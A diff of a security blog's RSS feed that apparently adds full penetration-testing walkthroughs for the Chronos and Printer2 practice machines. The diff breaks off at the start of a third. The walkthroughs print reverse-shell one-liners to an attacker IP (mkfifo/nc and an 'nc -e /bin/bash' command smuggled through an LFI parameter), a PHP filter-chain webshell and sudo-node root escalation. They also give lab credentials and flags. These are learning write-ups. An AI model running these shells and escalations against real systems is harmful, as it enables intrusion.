-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Host is up (0.00030s latency).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE  SERVICE    VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open   ssh        OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open   http       Apache httpd 2.4.29 ((Ubuntu))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3306/tcp closed mysql
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8080/tcp closed http-proxy
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and Apache were publicly accessible, so web enumeration became the next step.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Chronos machine.</description>
+      <content:encoded><![CDATA[<h2 id="chronos---walkthrough">Chronos - Walkthrough</h2>
+<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.151.249.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.151.249.111</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a <strong>command injection vulnerability</strong>, and escalate privileges by exploiting a vulnerable <strong>express-fileupload</strong> application running on an internal service.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/chronos/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.151.249.111
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.151.249.111:22
+</span></span><span style="display:flex;"><span>Open 10.151.249.111:80
+</span></span><span style="display:flex;"><span>Open 10.151.249.111:8000
+</span></span></code></pre></div><p>To gather additional information, I performed a full Nmap scan.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sSCV -A -p22,80,3306,8080 -oN nmap/ports 10.151.249.111
+</span></span></code></pre></div><h3 id="nmap-output">Nmap Output</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-26 00:07 +0200
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Nmap scan report for 10.151.249.111
+</span></span><span style="display:flex;"><span>Host is up (0.00030s latency).
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT     STATE  SERVICE    VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open   ssh        OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
+</span></span><span style="display:flex;"><span>80/tcp   open   http       Apache httpd 2.4.29 ((Ubuntu))
+</span></span><span style="display:flex;"><span>3306/tcp closed mysql
+</span></span><span style="display:flex;"><span>8080/tcp closed http-proxy
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux
+</span></span></code></pre></div><p>Only SSH and Apache were publicly accessible, so web enumeration became the next step.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="apache-web-server">Apache Web Server</h2>
+<p>Browsing to the web server initially displayed a simple page showing only the text <strong>&ldquo;Chronos&rdquo;</strong> in a custom font.</p>
+<p><img alt="Http" loading="lazy" src="/images/vulnhub/chronos/http.png"></p>
+<p>Viewing the page source revealed an interesting virtual host:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>chrono.local
+</span></span></code></pre></div><p>After adding the hostname to my <code>/etc/hosts</code> file, the website changed and loaded the actual application. This page displayed the current date and time.</p>
+<p>Inspecting the browser&rsquo;s <strong>Developer Tools</strong> showed that the application retrieved the time using the following endpoint:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/date?format=base58
+</span></span></code></pre></div><p>The <code>format</code> parameter immediately stood out because its value appeared to be passed directly to the backend without proper validation, making it a good candidate for command injection testing.</p>
+<hr>
+<h2 id="command-injection">Command Injection</h2>
+<p>To verify my suspicion, I began testing the <code>format</code> parameter with simple command injection payloads. The application executed the supplied commands, confirming the vulnerability.</p>
+<p>After confirming code execution, I attempted to obtain a reverse shell. A standard Netcat payload failed, likely because the target&rsquo;s version of <code>nc</code> did not support the required options.</p>
+<p>I then switched to the classic <code>mkfifo</code> reverse shell payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2&gt;&amp;<span style="color:#ae81ff">1</span> | nc 10.151.249.142 <span style="color:#ae81ff">9001</span> &gt;/tmp/f
+</span></span></code></pre></div><p>This payload successfully connected back to my listener and provided a shell as the <code>www-data</code> user.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--imera">www-data → imera</h3>
+<p>Checking sudo permissions showed that <code>www-data</code> had no useful privileges.</p>
+<p>While enumerating the system, I noticed a service listening only on localhost.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>127.0.0.1:8080
+</span></span></code></pre></div><p>I forwarded the port to my attacking machine using <code>socat</code>.</p>
+<p><img alt="Port Forwarding" loading="lazy" src="/images/vulnhub/chronos/socat.png"></p>
+<p>After opening the forwarded port in the browser, the page simply displayed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Coming Soon...
+</span></span></code></pre></div><p><img alt="Coming Soon" loading="lazy" src="/images/vulnhub/chronos/co_soon.png"></p>
+<p>Searching the filesystem for this string quickly located the application&rsquo;s source code.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>grep -R <span style="color:#e6db74">&#34;Coming Soon&#34;</span> /opt
+</span></span></code></pre></div><p><img alt="Searching /opt" loading="lazy" src="/images/vulnhub/chronos/opt.png"></p>
+<p>The search pointed to an <code>index.js</code> file.</p>
+<p>Inspecting it revealed the application was using the vulnerable <strong>express-fileupload</strong> package.</p>
+<p><img alt="Application Source" loading="lazy" src="/images/vulnhub/chronos/serv_js.png"></p>
+<p>Searching for public exploits led to a known exploit for this vulnerable version.</p>
+<p><img alt="Exploit Reference" loading="lazy" src="/images/vulnhub/chronos/exp_git.png"></p>
+<p>Executing the exploit successfully provided a shell as <strong>imera</strong>.</p>
+<p><img alt="Shell as imera" loading="lazy" src="/images/vulnhub/chronos/rev_imera.png"></p>
+<hr>
+<h3 id="stabilizing-the-shell">Stabilizing the Shell</h3>
+<p>To obtain a fully interactive shell, I upgraded the TTY.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 -c <span style="color:#e6db74">&#34;import pty; pty.spawn(&#39;/bin/bash&#39;)&#34;</span>
+</span></span></code></pre></div><p>After backgrounding the shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>stty raw -echo; fg
+</span></span><span style="display:flex;"><span>export TERM<span style="color:#f92672">=</span>xterm
+</span></span></code></pre></div><p>To maintain persistent access, I added my public SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>mkdir ~/.ssh
+</span></span><span style="display:flex;"><span>vi ~/.ssh/authorized_keys
+</span></span></code></pre></div><p>I was then able to connect directly through SSH.</p>
+<p><img alt="SSH as imera" loading="lazy" src="/images/vulnhub/chronos/ssh_imera.png"></p>
+<hr>
+<h3 id="imera--root">imera → root</h3>
+<p>After obtaining access as <code>imera</code>, I checked the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>imera</code> could execute both <code>node</code> and <code>npm</code> as <strong>root</strong> without requiring a password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>(ALL) NOPASSWD: /usr/local/bin/npm *
+</span></span><span style="display:flex;"><span>(ALL) NOPASSWD: /usr/local/bin/node *
+</span></span></code></pre></div><p>Since <code>node</code> can execute arbitrary JavaScript code, this effectively allows arbitrary command execution as the root user.</p>
+<p>A root shell can be spawned directly using Node&rsquo;s <code>child_process</code> module:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/local/bin/node -e <span style="color:#e6db74">&#39;require(&#34;child_process&#34;).spawn(&#34;/bin/sh&#34;,{stdio:[0,1,2]})&#39;</span>
+</span></span></code></pre></div><p><img alt="Sudo Permissions" loading="lazy" src="/images/vulnhub/chronos/sudo_perm_imera.png"></p>
+<p>Executing the command immediately spawned a root shell, completing the privilege escalation.</p>
+<hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>byBjaHJvbm9zIHBlcm5hZWkgZmlsZSBtb3UK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>o chronos pernaei file mou
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>YXBvcHNlIHNpb3BpIG1hemV1b3VtZSBvbmVpcmEK
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Decoded:
+</span></span><span style="display:flex;"><span>apopse siopi mazeuoume oneira
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Printer2 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/printer2/</link>
       <pubDate>Tue, 14 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/printer2/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.23&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion (LFI) vulnerability combined with a PHP filter chain, and escalate privileges by abusing a backdoored CUPS filter together with an insecure sudo configuration.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/printer2/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.23 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT    STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp  open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp  open  http    Apache httpd 2.4.56 ((Debian))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;631/tcp open  ipp     CUPS 2.3
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only three services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Printer2 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.23</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion (LFI) vulnerability combined with a PHP filter chain, and escalate privileges by abusing a backdoored CUPS filter together with an insecure sudo configuration.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/printer2/vm.png"></p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.23 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT    STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp  open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
+</span></span><span style="display:flex;"><span>80/tcp  open  http    Apache httpd 2.4.56 ((Debian))
+</span></span><span style="display:flex;"><span>631/tcp open  ipp     CUPS 2.3
+</span></span></code></pre></div><p>Only three services were exposed:</p>
+<ul>
+<li>SSH</li>
+<li>Apache HTTP</li>
+<li>CUPS (IPP)</li>
+</ul>
+<p>Since SSH required valid credentials, web enumeration was the obvious starting point.</p>
+<hr>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing to the website revealed a simple hardware store homepage.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hmv/printer2/http.png"></p>
+<p>While inspecting the page source, I discovered a hostname that appeared to be intended as a virtual host.</p>
+<p>Adding the hostname to <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>10.10.10.23 printer4life.printer.hmv
+</span></span></code></pre></div><p><img alt="Editing /etc/hosts" loading="lazy" src="/images/hmv/printer2/etc_hosts.png"></p>
+<p>After visiting the new host, a different page was displayed containing the message:</p>
+<blockquote>
+<p>I love printers so much! I print every minute.</p>
+</blockquote>
+<p>along with several printer-related links.</p>
+<p><img alt="Virtual host" loading="lazy" src="/images/hmv/printer2/vhost.png"></p>
+<hr>
+<h3 id="local-file-inclusion">Local File Inclusion</h3>
+<p>The application accepted a <code>page</code> parameter, making it a good candidate for Local File Inclusion testing.</p>
+<p>The vulnerability was confirmed immediately:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#e6db74">&#39;http://printer4life.printer.hmv/index.php?page=/etc/passwd&#39;</span> | tail -n <span style="color:#ae81ff">33</span> | bat -l html
+</span></span></code></pre></div><p><img alt="LFI" loading="lazy" src="/images/hmv/printer2/lfi.png"></p>
+<p>Reading <code>/etc/passwd</code> revealed two interesting users:</p>
+<ul>
+<li><code>mabelle</code></li>
+<li><code>kierra</code></li>
+</ul>
+<p><img alt="Users from /etc/passwd" loading="lazy" src="/images/hmv/printer2/lfi_users.png"></p>
+<hr>
+<h3 id="php-filter-chain-remote-code-execution">PHP Filter Chain Remote Code Execution</h3>
+<p>After confirming the Local File Inclusion vulnerability, I first tested whether PHP stream wrappers were enabled by using the <code>php://filter</code> wrapper to read and encode the contents of <code>index.php</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl <span style="color:#e6db74">&#39;http://printer4life.printer.hmv/index.php?page=php://filter/convert.base64-encode/resource=index.php&#39;</span>
+</span></span></code></pre></div><p>The request was successful, confirming that PHP filters could be used through the vulnerable <code>page</code> parameter.</p>
+<p><img alt="Check php filter" loading="lazy" src="/images/hmv/printer2/filter_suc.png"></p>
+<p>With the ability to include PHP streams, I attempted to escalate the LFI into Remote Code Execution using a PHP filter chain.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://github.com/synacktiv/php_filter_chain_generator">https://github.com/synacktiv/php_filter_chain_generator</a></li>
+</ul>
+<p>The payload was generated using the following command:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 php_filter_chain_generator.py --chain <span style="color:#e6db74">&#39;&lt;?=`$_GET[0]` ?&gt;&#39;</span>
+</span></span></code></pre></div><p>The generated filter chain was then supplied through the <code>page</code> parameter, allowing PHP code execution.</p>
+<p>To obtain a reverse shell, I used:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#e6db74">&#34;http://printer4life.printer.hmv/index.php?page=&lt;generated_payload&gt;&amp;0=nc+-e+/bin/bash+10.10.10.2+9001&#34;</span>
+</span></span></code></pre></div><p>The command executed successfully, resulting in a reverse shell as <code>www-data</code>.</p>
+<p><img alt="Command execution" loading="lazy" src="/images/hmv/printer2/whoami.png"></p>
+<p><img alt="Reverse shell" loading="lazy" src="/images/hmv/printer2/shell.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--mabelle">www-data → mabelle</h3>
+<p>After gaining command execution as <code>www-data</code>, I started enumerating the filesystem looking for credentials or sensitive information.</p>
+<p>The default web root (<code>/var/www/html</code>) did not contain anything useful. However, the virtual host directory contained credentials belonging to <code>mabelle</code>.</p>
+<p><img alt="Recovered password" loading="lazy" src="/images/hmv/printer2/mabelle_passwd.png"></p>
+<p>Using the recovered password, I switched to the <code>mabelle</code> user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su - mabelle
+</span></span></code></pre></div><p>After enumerating Mabelle&rsquo;s home directory, I found an SSH private key, allowing me to establish a stable SSH session.</p>
+<p><img alt="SSH private key" loading="lazy" src="/images/hmv/printer2/mabelle_ssh.png"></p>
+<p>Recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: mabelle
+</span></span><span style="display:flex;"><span>Password: LIrmxk8EYtD
+</span></span></code></pre></div><p>SSH authentication was successful.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/printer2/ssh_mabelle.png"></p>
+<hr>
+<h3 id="mabelle--kierra">mabelle → kierra</h3>
+<p>The first thing I checked was sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>Mabelle had no sudo privileges.</p>
+<p><img alt="No sudo permissions" loading="lazy" src="/images/hmv/printer2/no_sudo.png"></p>
+<p>Checking locally listening ports revealed an unusual service on port <strong>1001</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ss -lntp
+</span></span></code></pre></div><p><img alt="Open ports" loading="lazy" src="/images/hmv/printer2/ports.png"></p>
+<p>Connecting to it with Netcat displayed a message mentioning that a backdoor had been added to a printer filter.</p>
+<p><img alt="Backdoor service" loading="lazy" src="/images/hmv/printer2/1001.png"></p>
+<p>Searching the filesystem revealed a CUPS source tree inside <code>/opt</code>.</p>
+<p><img alt="CUPS source" loading="lazy" src="/images/hmv/printer2/opt_cups.png"></p>
+<p>To identify the modifications, I archived the source code:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tar cvf /tmp/cups.tar cups-2.3.3/
+</span></span></code></pre></div><p>I then downloaded the official CUPS 2.3.3 source code from GitHub and compared the two directories.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>diff -ruN origin/filter/ back/filter/ | less -R
+</span></span></code></pre></div><p>The comparison revealed a backdoored printer filter.</p>
+<p><img alt="Backdoored source" loading="lazy" src="/images/hmv/printer2/found_back.png"></p>
+<p>Interacting with the service on port <strong>1001</strong> produced another password.</p>
+<p>The credentials did not work for <code>root</code>, but they successfully authenticated as <code>kierra</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: kierra
+</span></span><span style="display:flex;"><span>Password: wK4EyQ15Cga
+</span></span></code></pre></div><p><img alt="Recovered kierra password" loading="lazy" src="/images/hmv/printer2/kierrar_passwd.png"></p>
+<hr>
+<h3 id="kierra--root">kierra → root</h3>
+<p>The first thing I checked after switching users was sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The user could execute the following binary without supplying a password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/lib/cups/filter/rastertopwg
+</span></span></code></pre></div><p><img alt="Sudo permissions" loading="lazy" src="/images/hmv/printer2/sudo_kierrar.png"></p>
+<p>This binary matched the backdoored filter discovered during the source code comparison.</p>
+<p>Executing the binary with the hidden backdoor parameter through <code>sudo</code> resulted in a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/printer2/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mabelle:LIrmxk8EYtD
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>kierra:wK4EyQ15Cga
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:63e2f2ec7e3dbae87afc4e0e86d0867b
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:052cf26a6e7e33790391c0d869e2e40c
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Translator - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/translator/</link>
       <pubDate>Mon, 06 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/translator/</guid>
-      
-      <description>&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/translator/vm.png&#34; alt=&#34;Translator VM&#34;&gt;&lt;/p&gt;
-&lt;h2 id=&#34;target-information&#34;&gt;Target Information&lt;/h2&gt;
-&lt;table&gt;
-	&lt;thead&gt;
-			&lt;tr&gt;
-					&lt;th&gt;Role&lt;/th&gt;
-					&lt;th&gt;IP Address&lt;/th&gt;
-			&lt;/tr&gt;
-	&lt;/thead&gt;
-	&lt;tbody&gt;
-			&lt;tr&gt;
-					&lt;td&gt;Attacker&lt;/td&gt;
-					&lt;td&gt;&lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/td&gt;
-			&lt;/tr&gt;
-			&lt;tr&gt;
-					&lt;td&gt;Machine&lt;/td&gt;
-					&lt;td&gt;&lt;code&gt;10.10.10.13&lt;/code&gt;&lt;/td&gt;
-			&lt;/tr&gt;
-	&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
